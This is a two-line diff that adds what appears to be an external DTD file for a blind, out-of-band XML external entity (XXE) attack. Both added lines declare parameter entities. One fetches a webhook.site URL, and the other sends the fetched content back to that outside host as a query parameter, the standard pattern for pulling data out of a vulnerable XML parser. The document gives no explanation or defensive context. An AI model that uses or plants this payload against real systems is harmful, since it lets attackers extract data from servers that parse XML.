@@ -1,0 +1,2 @@
+<!ENTITY % info SYSTEM "https://webhook.site/c179ace3-eb38-4e3c-93da-1f2ac5c5bd7d">
+<!ENTITY % oob "<!ENTITY content SYSTEM 'https://webhook.site/c179ace3-eb38-4e3c-93da-1f2ac5c5bd7d/?content=%info;'>">
